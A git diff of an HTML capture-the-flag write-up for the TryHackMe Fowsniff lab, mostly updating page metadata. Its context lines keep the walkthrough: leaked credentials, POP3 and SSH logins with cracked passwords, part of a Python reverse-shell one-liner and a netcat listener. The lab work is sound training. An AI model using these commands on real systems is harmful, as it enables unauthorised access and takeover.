@@ -4,7 +4,20 @@
   <meta charset="utf-8" />
   <meta name="viewport" content="width=device-width,initial-scale=1" />
   <title>Fowsniff (TryHackMe) — Writeup | SVFEAR</title>
-  <meta name="description" content="TryHackMe Fowsniff writeup — Recon, POP3 exploitation, credential cracking, and privilege escalation walkthrough."/>
+<meta name="description" content="TryHackMe Fowsniff: recon, POP3 exploitation, credential cracking and privilege escalation, written as a walkthrough you can follow.">
+<link rel="canonical" href="https://svfear.github.io/cyberseeker/fowsniff.html">
+<meta property="og:site_name" content="Ahmed Mahmoud (svfear)">
+<meta property="og:title" content="Fowsniff (TryHackMe) — Writeup">
+<meta property="og:description" content="TryHackMe Fowsniff: recon, POP3 exploitation, credential cracking and privilege escalation, written as a walkthrough you can follow.">
+<meta property="og:image" content="https://svfear.github.io/cyberseeker/og-card.png?v=39914ea487">
+<meta property="og:image:width" content="1200">
+<meta property="og:image:height" content="630">
+<meta property="og:url" content="https://svfear.github.io/cyberseeker/fowsniff.html">
+<meta property="og:type" content="article">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:title" content="Fowsniff (TryHackMe) — Writeup">
+<meta name="twitter:description" content="TryHackMe Fowsniff: recon, POP3 exploitation, credential cracking and privilege escalation, written as a walkthrough you can follow.">
+<meta name="twitter:image" content="https://svfear.github.io/cyberseeker/og-card.png?v=39914ea487">
   <style>
     :root {
       --bg:#07130b;
@@ -72,7 +85,6 @@
   </style>
   <!-- Article theme: matches the main site palette -->
   <!-- Shared interactions: scroll progress, section tracking, reveals, counters, copy controls, and write-up search/filters -->
-
 <!-- ===== SVFEAR REBRAND PREVIEW LAYER ===== -->
 <style id="svfear-brand">
 .nav-logo,.site-bar-logo,.foot-brand{display:inline-flex;align-items:center;gap:.6rem;letter-spacing:.16em;font-weight:700}
@@ -92,22 +104,10 @@
   <link rel="icon" type="image/png" sizes="192x192" href="favicon-192.png">
   <link rel="apple-touch-icon" href="apple-touch-icon.png">
   <link rel="manifest" href="manifest.json">
-  <link rel="canonical" href="https://svfear.github.io/cyberseeker/fowsniff.html">
   <script type="application/ld+json">{"@context":"https://schema.org","@type":"BreadcrumbList","itemListElement":[{"@type":"ListItem","position":1,"name":"Home","item":"https://svfear.github.io/cyberseeker/"},{"@type":"ListItem","position":2,"name":"Write-ups","item":"https://svfear.github.io/cyberseeker/writeups.html"},{"@type":"ListItem","position":3,"name":"Fowsniff (TryHackMe) — Writeup","item":"https://svfear.github.io/cyberseeker/fowsniff.html"}]}</script>
 <link rel="stylesheet" href="fonts.css">
 <link rel="stylesheet" href="article.css">
 <link rel="stylesheet" href="v2.css">
-<meta property="og:title" content="Fowsniff (TryHackMe) — Writeup | SVFEAR">
-<meta property="og:description" content="TryHackMe Fowsniff writeup — Recon, POP3 exploitation, credential cracking, and privilege escalation walkthrough. Last updated 22 Dec 2026.">
-<meta property="og:image" content="https://svfear.github.io/cyberseeker/og-image.jpg?v=a6da8c3fe6">
-<meta property="og:image:width" content="1200">
-<meta property="og:image:height" content="630">
-<meta property="og:url" content="https://svfear.github.io/cyberseeker/fowsniff.html">
-<meta property="og:type" content="website">
-<meta name="twitter:card" content="summary_large_image">
-<meta name="twitter:title" content="Fowsniff (TryHackMe) — Writeup | SVFEAR">
-<meta name="twitter:description" content="TryHackMe Fowsniff writeup — Recon, POP3 exploitation, credential cracking, and privilege escalation walkthrough. Last updated 22 Dec 2026.">
-<meta name="twitter:image" content="https://svfear.github.io/cyberseeker/og-image.jpg?v=a6da8c3fe6">
 <link rel="stylesheet" href="nav.css">
 </head>
 <body>
@@ -161,7 +161,6 @@
     <a target="_blank" rel="noopener noreferrer" class="bar-cv" href="resume.pdf">CV</a>
   </div>
 </header>
-
 <main class="wrap">
   <div class="art-top">
     <p class="crumb"><a href="writeups.html">Write-ups</a><span>/</span>TryHackMe</p>
@@ -176,7 +175,6 @@
       <div><dt>Evidence</dt><dd>Screenshots</dd></div>
     </dl>
   </div>
-
   <div class="art-layout">
     <aside class="toc" id="toc" aria-label="Contents"></aside>
     <article class="art-body">
@@ -189,9 +187,7 @@
       </div>
     </header>
     
-
     
-
     <section id="nmap" class="card">
       <h2>Nmap</h2>
       <p>Initial scan for open services:</p>
@@ -199,13 +195,11 @@
       <div class="img-wrap"><img class="screenshot" src="assets2/nmap.png" alt="nmap scan result"></div>
       <p>Discovered four open ports: <strong>22 (SSH), 80 (HTTP), 110 (POP3), and 143 (IMAP)</strong>.</p>
     </section>
-
     <section id="recon" class="card">
       <h2>Website Recon</h2>
       <p>Checked the web server and found a notice about a <strong>data breach</strong>. This hinted that sensitive data might be publicly leaked.</p>
       <div class="img-wrap"><img class="screenshot" src="assets2/website.png" alt="webpage screenshot"></div>
     </section>
-
     <section id="github" class="card">
       <h2>GitHub Leak Discovery</h2>
       <p>Used Google Dorking to find any references to <code>fowsniff</code> on GitHub:</p>
@@ -223,7 +217,6 @@ sciana@fowsniff:f7fd98d380735e859f8b2ffbbede5a7e
       <p>Created <code>users.txt</code> and <code>passwords.txt</code> lists to attempt password cracking.</p>
        <div class="img-wrap"><img class="screenshot" src="assets2/wordlist.png" alt="results"></div>
     </section>
-
     <section id="pop3" class="card">
       <h2>POP3 Enumeration & Exploitation</h2>
       <p>Since port 110 (POP3) was open, attempted login using cracked credentials. Metasploit confirmed a valid login:</p>
@@ -241,42 +234,32 @@ PASS scoobydoo2
 LIST
 RETR 1
       Dear All,
-
 A few days ago, a malicious actor was able to gain entry to
 our internal email systems. The attacker was able to exploit
 incorrectly filtered escape characters within our SQL database
 to access our login credentials. Both the SQL and authentication
 system used legacy methods that had not been updated in some time.
-
 We have been instructed to perform a complete internal system
 overhaul. While the main systems are "in the shop," we have
 moved to this isolated, temporary server that has minimal
 functionality.
-
 This server is capable of sending and receiving emails, but only
 locally. That means you can only send emails to other users, not
 to the world wide web. You can, however, access this system via 
 the SSH protocol.
-
 The temporary password for SSH is "S1ck3nBluff+secureshell"
-
 You MUST change this password as soon as possible, and you will do so under my
 guidance. I saw the leak the attacker posted online, and I must say that your
 passwords were not very secure.
-
 Come see me in my office at your earliest convenience and we'll set it up.
-
 Thanks,
 A.J Stone
-
       
       </code></pre>
-
       <p>Inside the first email, found a leaked SSH password:</p>
       <p>Inside the seconed email, found baksteen !:</p>
       <pre><code>The temporary password for SSH is "S1ck3nBluff+secureshell"</code></pre>
     </section>
-
     <section id="ssh" class="card">
       <h2>SSH Access</h2>
       <pre><code>ssh baksteen@10.10.147.226
@@ -284,7 +267,6 @@ Password: S1ck3nBluff+secureshell</code></pre>
       <div class="img-wrap"><img class="screenshot" src="assets2/ssh.png" alt="ssh login screenshot"></div>
       <p>Gained access as <code>baksteen</code> (non-root). Next, privilege escalation.</p>
     </section>
-
     <section id="priv-esc" class="card">
       <h2>Privilege Escalation</h2>
       <p>Enumerated files owned by the <code>users</code> group:</p>
@@ -302,7 +284,6 @@ p=subprocess.call(["/bin/sh","-i"]);'</code></pre>
       <pre><code>echo "" > /root/.ssh/known_hosts</code></pre>
       <pre><code>nc -lvnp 1234</code></pre>
     </section>
-
     <section id="root" class="card">
       <h2>Root Shell</h2>
       <div class="img-wrap"><img class="screenshot" src="assets2/root.png" alt="root access screenshot"></div>
@@ -310,14 +291,12 @@ p=subprocess.call(["/bin/sh","-i"]);'</code></pre>
     </section>
     </article>
   </div>
-
   <div class="art-end">
     <a class="btn" href="cowboyhacker.html">&larr; CowBoyHacker</a>
     <a class="btn pri" href="web-pen-methedology.html">Web penetration testing methodology &rarr;</a>
     <span class="sp"></span>
     <a class="btn" href="index.html#contact">Contact</a>
   </div>
-
   <footer class="foot">
       <p class="stamp">Last updated <time datetime="2026-12-22">22 Dec 2026</time></p>
     <span>&copy; 2026 Ahmed Mahmoud</span>
@@ -326,7 +305,6 @@ p=subprocess.call(["/bin/sh","-i"]);'</code></pre>
     <span class="sp"><button class="kbtn" type="button" data-cmdk><kbd>&#8984;K</kbd> search</button></span>
   </footer>
 </main>
-
 <button class="up" type="button" aria-label="Back to top">&#8593;</button>
 <script src="v2.js" defer></script>
 </body>
